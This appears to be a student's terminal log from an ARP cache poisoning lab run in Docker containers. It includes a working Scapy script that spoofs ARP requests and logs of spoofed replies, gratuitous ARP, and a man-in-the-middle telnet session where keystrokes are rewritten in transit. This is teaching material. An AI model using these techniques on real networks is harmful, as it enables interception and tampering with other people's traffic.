@@ -1,0 +1,189 @@
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # Enter the lab setup directory
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ cd ~/Downloads/Labsetup
+bash: cd: /home/seed/Downloads/Labsetup: No such file or directory
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ 
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # Build Docker images from Dockerfiles, then start containers in detached mode
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ dcbuild          # = docker compose build
+HostA uses an image, skipping
+HostB uses an image, skipping
+HostM uses an image, skipping
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ dcup -d          # = docker compose up -d   (-d = detached/background)
+Creating M-10.9.0.105 ... done
+Creating B-10.9.0.6   ... done
+Creating A-10.9.0.5   ... done
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ 
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # Verify containers are running
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ dockps           # lists ID + name for each container
+e9bfb83cc26b  A-10.9.0.5
+373738c9e784  B-10.9.0.6
+5844b50b9f15  M-10.9.0.105
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # Show all network interfaces and filter for bridge + subnet addresses
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ ip address | grep -E "br-|10.9.0\."
+3: br-0ee19578db5e: <NO-CARRIER,BROADCAST,MULTICAST,UP> mtu 1500 qdisc noqueue state DOWN group default 
+    inet 192.168.60.1/24 brd 192.168.60.255 scope global br-0ee19578db5e
+5: br-d82a14c4711c: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default 
+    inet 10.9.0.1/24 brd 10.9.0.255 scope global br-d82a14c4711c
+7: veth9d4b424@if6: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master br-d82a14c4711c state UP group default 
+9: veth7a2cabc@if8: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master br-d82a14c4711c state UP group default 
+11: vethf51573d@if10: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue master br-d82a14c4711c state UP group default 
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ 
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ cat << 'EOF' > volumes/task1a_request.py
+> #!/usr/bin/env python3
+> from scapy.all import *
+> 
+> IP_A = "10.9.0.5"
+> MAC_A = "02:42:0a:09:00:05"
+> 
+> IP_B = "10.9.0.6"
+> MAC_M = "02:42:0a:09:00:69"
+> 
+> # Construct Layer-2 Ethernet Frame and Layer-3 ARP Request
+> ether = Ether(src=MAC_M, dst=MAC_A)
+> arp = ARP(
+>     op=1,                       # 1 = ARP Request
+>     psrc=IP_B,                  # Spoofed sender IP (claims to be Host B)
+>     hwsrc=MAC_M,                # Attacker MAC (Host M)
+>     pdst=IP_A,                  # Target IP (Host A, recipient)
+>     hwdst="00:00:00:00:00:00"   # Unknown target MAC in requests
+> )
+> 
+> pkt = ether / arp
+> print("[*] Sending spoofed ARP Request to Host A...")
+> sendp(pkt, iface="eth0")       # sendp operates at Layer 2
+> EOF
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ chmod +x volumes/task1a_request.py
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ 
+[Terminal 1 - Host A]:
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ docksh e9bfb83cc26b
+root@e9bfb83cc26b:/# arp -n
+
+[Terminal 2 - Host M]:
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ docksh 5844b50b9f15
+root@5844b50b9f15:/# python3 /volumes/task1a_request.py
+[*] Sending spoofed ARP Request to Host A...
+.
+Sent 1 packets.
+root@5844b50b9f15:/# 
+
+[Terminal 1 - Host A]:
+root@e9bfb83cc26b:/# arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:69   C                     eth0
+root@e9bfb83cc26b:/# 
+--- Task 1.B Execution Log ---
+[Terminal 1 - Host A]:
+root@e9bfb83cc26b:/# ping -c 1 10.9.0.6
+PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
+64 bytes from 10.9.0.6: icmp_seq=1 ttl=64 time=0.268 ms
+
+--- 10.9.0.6 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.268/0.268/0.268/0.000 ms
+
+root@e9bfb83cc26b:/# arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:06   C                     eth0
+
+[Terminal 2 - Host M (Scenario 1)]:
+root@5844b50b9f15:/# python3 /volumes/task1b_reply.py
+[*] Sending spoofed ARP Reply to Host A...
+.
+Sent 1 packets.
+
+[Terminal 1 - Host A (Scenario 1 Verified)]:
+root@e9bfb83cc26b:/# arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:69   C                     eth0
+
+[Terminal 1 - Host A (Scenario 2 - Delete Entry)]:
+root@e9bfb83cc26b:/# arp -d 10.9.0.6
+root@e9bfb83cc26b:/# arp -n
+(empty)
+
+[Terminal 2 - Host M (Scenario 2)]:
+root@5844b50b9f15:/# python3 /volumes/task1b_reply.py
+[*] Sending spoofed ARP Reply to Host A...
+.
+Sent 1 packets.
+
+[Terminal 1 - Host A (Scenario 2 Verified - Unsolicited Reply Dropped)]:
+root@e9bfb83cc26b:/# arp -n
+(empty)
+--- Task 1.C Execution Log ---
+[Terminal 2 - Host M (Scenario 1)]:
+root@5844b50b9f15:/# python3 /volumes/task1c_gratuitous.py
+[*] Broadcasting Gratuitous ARP packet for 10.9.0.6...
+.
+Sent 1 packets.
+
+[Terminal 1 - Host A (Scenario 1 Verified)]:
+root@e9bfb83cc26b:/# ping -c 1 10.9.0.6
+PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
+64 bytes from 10.9.0.6: icmp_seq=1 ttl=64 time=0.223 ms
+
+--- 10.9.0.6 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.223/0.223/0.223/0.000 ms
+root@e9bfb83cc26b:/# arp -n      
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:69   C                     eth0
+
+[Terminal 1 - Host A (Scenario 2 - Delete Entry)]:
+root@e9bfb83cc26b:/# arp -d 10.9.0.6
+root@e9bfb83cc26b:/# arp -n
+(empty)
+
+[Terminal 2 - Host M (Scenario 2)]:
+root@5844b50b9f15:/# python3 /volumes/task1c_gratuitous.py
+[*] Broadcasting Gratuitous ARP packet for 10.9.0.6...
+.
+Sent 1 packets.
+
+[Terminal 1 - Host A (Scenario 2 Verified - Broadcast Dropped When Entry Absent)]:
+root@e9bfb83cc26b:/# arp -n
+(empty)
+--- Task 2 Step 2 (ip_forward=0) & Step 3 (ip_forward=1) Execution Log ---
+[Terminal 1 - Host A (ip_forward=0 Test)]:
+root@e9bfb83cc26b:/# arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:69   C                     eth0
+10.9.0.105               ether   02:42:0a:09:00:69   C                     eth0
+root@e9bfb83cc26b:/# ping -c 4 10.9.0.6
+PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
+
+--- 10.9.0.6 ping statistics ---
+4 packets transmitted, 0 received, 100% packet loss, time 3064ms
+
+[Terminal 1 - Host A (ip_forward=1 Test)]:
+root@e9bfb83cc26b:/# ping -c 4 10.9.0.6
+PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
+64 bytes from 10.9.0.6: icmp_seq=1 ttl=63 time=0.369 ms
+From 10.9.0.105: icmp_seq=2 Redirect Host(New nexthop: 10.9.0.6)
+64 bytes from 10.9.0.6: icmp_seq=2 ttl=63 time=0.189 ms
+From 10.9.0.105: icmp_seq=3 Redirect Host(New nexthop: 10.9.0.6)
+64 bytes from 10.9.0.6: icmp_seq=3 ttl=63 time=0.187 ms
+From 10.9.0.105: icmp_seq=4 Redirect Host(New nexthop: 10.9.0.6)
+64 bytes from 10.9.0.6: icmp_seq=4 ttl=63 time=0.210 ms
+
+--- 10.9.0.6 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3040ms
+rtt min/avg/max/mdev = 0.187/0.238/0.369/0.075 ms
+--- Task 2 Step 4 (Live MITM Telnet Keystroke Tampering) Execution Log ---
+[Terminal 2 - Host M]:
+root@5844b50b9f15:/# python3 /volumes/mitm_telnet.py
+[*] Sniffing Telnet traffic on eth0 with filter: tcp and (ether src 02:42:0a:09:00:05 or ether src 02:42:0a:09:00:06)
+[A -> B] Tampered: b'ls' -> b'ZZ'
+[A -> B] Tampered: b'\r\x00' -> b'\r\x00'
+[A -> B] Tampered: b're' -> b'ZZ'
+[A -> B] Tampered: b'tr' -> b'ZZ'
+[A -> B] Tampered: b'e' -> b'Z'
+[A -> B] Tampered: b'\x7f' -> b'\x7f'
+[A -> B] Tampered: b'f' -> b'Z'
+[A -> B] Tampered: b'c' -> b'Z'
+[A -> B] Tampered: b'h' -> b'Z'
+
+[Terminal 1 - Host A (Telnet Session on Server B)]:
+seed@373738c9e784:~$ ZZ
+-bash: ZZ: command not found
+seed@373738c9e784:~$ 
+(All alphanumeric characters typed by Host A were modified on-the-fly to 'Z' by Host M before reaching Host B; Host B echoed 'ZZ' back to Host A).
